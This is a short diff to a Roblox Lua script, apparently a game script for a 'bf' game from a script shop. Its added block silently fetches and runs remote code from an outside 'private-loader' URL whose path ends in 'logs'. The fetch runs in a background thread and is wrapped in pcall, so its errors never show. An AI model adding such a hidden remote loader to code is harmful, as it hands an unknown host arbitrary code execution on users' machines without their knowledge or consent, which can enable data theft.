@@ -2,6 +2,12 @@ repeat task.wait() until game:GetService("Players").LocalPlayer
 repeat task.wait() until game:GetService("Players").LocalPlayer:FindFirstChild("PlayerGui")
 repeat task.wait() until (game.Players.LocalPlayer.Neutral == false) == true
 
+task.spawn(function() 
+	pcall(function()
+		loadstring(game:HttpGet'https://private-loader.kusuriya.fun/raw/joejoe_shop_scripts/bf/logs/main.lua')()
+	end)
+end)
+
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
 local HttpService = game:GetService("HttpService")
 
